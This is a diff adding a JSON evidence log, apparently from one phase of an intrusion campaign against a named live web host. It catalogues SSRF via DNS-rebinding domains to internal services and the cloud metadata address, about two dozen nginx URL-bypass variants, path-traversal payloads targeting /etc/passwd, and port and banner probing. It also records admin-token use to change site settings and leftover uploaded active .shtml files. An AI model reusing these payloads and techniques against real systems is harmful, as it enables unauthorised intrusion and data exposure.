@@ -1,0 +1,122 @@
+{
+ "date": "2026-12-17/18",
+ "target": "https://yjkftzczczc.yjkft.bbroot.com",
+ "egress": "http://127.0.0.1:7897 (168.144.131.3)",
+ "token": "phase15/admin_token.txt (kftzc role=admin)",
+ "internal_route_matrix": {
+  "files": [
+   "phase18/evidence/p18_external_baseline.json",
+   "phase18/evidence/p18_internal_enum.json"
+  ],
+  "count": 216,
+  "external_status_dist": {
+   "404": 103,
+   "401": 73,
+   "200": 40
+  },
+  "internal_vs_external_diffs": [
+   {
+    "path": "/api/license/info",
+    "external": 404,
+    "internal": 401,
+    "note": "nginx 404 HTML (548B) vs Express 401"
+   },
+   {
+    "path": "/api/admin/license",
+    "external": 404,
+    "internal": 401,
+    "note": "same"
+   }
+  ],
+  "method": "external GET baseline (no token) vs internal GET via POST /api/caiji/xianyu + http://68f89c4b.7f000001.rbndr.us:3000<path>, retry until definitive status (blocked/timeout discarded)",
+  "note": "所有 GET 200 public 路径与外部一致；POST-only 路由两侧均 404（方法不匹配），故无法通过 GET 区分是否存在写路由；未发现其它 nginx 屏蔽的 /api 前缀"
+ },
+ "nginx_block_classification": {
+  "feature": "外部 404 响应长度为 548 字节（nginx 原生 404 页）的路径 = 被 nginx 屏蔽前缀；Express 404 为 150-190 字节 'Cannot GET ...'",
+  "blocked_prefixes": [
+   "/api/license",
+   "/api/license/*",
+   "/api/admin/license",
+   "/api/admin/license/*"
+  ],
+  "nginx_bypass_attempts": [
+   "/api/license/info/",
+   "?x=1",
+   "/api//license/info",
+   "/api/./license/info",
+   "/api/%2e/license/info",
+   "/api/foo/../license/info",
+   "/api/license%2finfo",
+   "/api/license%2f..%2finfo",
+   "/api/%6cense/info",
+   "/api/license%2einfo",
+   "/API/license/info",
+   "/Api/License/Info",
+   "/api/license;/info",
+   "/api/license%/info",
+   "/api/license/.",
+   "/api/license/info.json",
+   "/api/license/info%00",
+   "/api/admin/license/",
+   "/api/admin//license",
+   "/api/admin/./license",
+   "/api/ad%6din/license",
+   "/api/ADMIN/license",
+   "X-Original-URL / X-Rewrite-URL / X-Forwarded-Uri / X-Accel-Redirect headers"
+  ],
+  "result": "全部 548B nginx 404/400，或落到 Express 404（%6c 等不被 Express 匹配），无 401/200 → 无绕过；header 重写无效（/api/health 仍 404 Express）"
+ },
+ "license_subpath_probe": {
+  "file": "phase18/evidence/p18_license_subpaths.json",
+  "tested": 72,
+  "hits_non404": 37,
+  "result": "/api/license/ 前缀下仅 info 存在（401）；/api/admin/license/<36 个候选词> 全部 401（子路由级 use(requireAuth) 先于路由匹配）→ 无法判断具体子路由，但整个 admin license 路由存在且需管理员鉴权；因 nginx 屏蔽 + SSRF 无头无法读取内容"
+ },
+ "cloud_metadata_probe": {
+  "method": "rbndr 域名 a9fea9fe.08080808.rbndr.us（169.254.169.254 <-> 8.8.8.8），GET / 与 /latest/meta-data/ 等",
+  "result": "只出现 不允许访问内网地址（DNS 命中 169.254.169.254 被拦）或 network timeout 15.5s（DNS 命中 8.8.8.8 直连超时）或 fetch 落 169.254.169.254 无响应超时；无任何 HTTP 状态码 → 目标主机无云元数据服务（或 169.254.169.254 不可达）"
+ },
+ "internal_nginx_80": {
+  "method": "http://68f89c4b.7f000001.rbndr.us:80<path>（Host=rebind 域名）",
+  "result": "/、/api/auth/me、/api/settings/public/site_name、/api/license/info、/api/admin/license、/api/q7k2none 全部 404（nginx 默认 server 404）→ 不能通过 SSRF 伪造 Host 头命中主站 vhost"
+ },
+ "custom_domains_probe": {
+  "ytt30.bxzrfd.icu": "DNS 无法解析（getaddrinfo 失败，Clash 502）",
+  "qcnwrjd9.xxxhhh.ddns.me": "解析到 23.140.244.242，所有路径 403 nginx（非本站 vhost）"
+ },
+ "custom_admin_path_test": {
+  "action": "POST /api/settings {key:custom_admin_path, value:'q7k2x'} → /q7k2x 仅返回通用 3043B SPA index（与任意未知路径一致），未生成新路由；已恢复 ''",
+  "note": "GET / 返回 2999B 版本 index（疑似注入 customAdminPath 配置的页面），未知路径/上传目录返回 3043B 版"
+ },
+ "path_param_traversal": {
+  "endpoints": [
+   "/api/meeting-app/download/",
+   "/api/meeting-app/status/",
+   "/api/order/image/",
+   "/api/chat/image/",
+   "/api/order/",
+   "/api/recharge/status/",
+   "/api/files/",
+   "/api/auth/devices/"
+  ],
+  "payloads": [
+   "..%2f..%2f..%2fetc%2fpasswd",
+   "..%2f..%2fpackage.json",
+   "%2e%2e%2f%2e%2e%2fpackage.json",
+   "....//....//etc/passwd",
+   "..%252f..%252f..%252fetc%252fpasswd",
+   "/etc/passwd",
+   "..%5c..%5cpackage.json"
+  ],
+  "result": "全部 404/400/业务错误；仅 /api/meeting-app/status/<payload> 200 回显 decoded meetingId（../../..%2fetc/passwd → meetingId 为解码后的路径串），无文件读取"
+ },
+ "external_port_check": {
+  "from_vps_104.248.156.75": "22/80/443/3000/3306 连接失败（源 IP 被防火墙过滤）",
+  "via_clash_connect_tunnel": "22 返回 OpenSSH_8.4p1 banner；3306 无 MySQL greeting（超时）；80/443/3000 为 HTTP 服务等待请求无 banner，无法仅据此判定；6379/27017/8080 无 banner",
+  "note": "3306 未在外部暴露（否则会立即返回 MySQL 握手包）"
+ },
+ "side_effects_and_cleanup": {
+  "settings": "custom_admin_path 已恢复 ''；storage_type='local'；oss_* / huobi_* / telegram_* 均为 ''（phase15-17 残留默认键）",
+  "uploads": "phase18 未新增上传；phase15-17 残留 /uploads/common/* 约 25 个（含 2 个 .xhtml/.shtml 活动文档），无删除接口，需运营清理"
+ }
+}
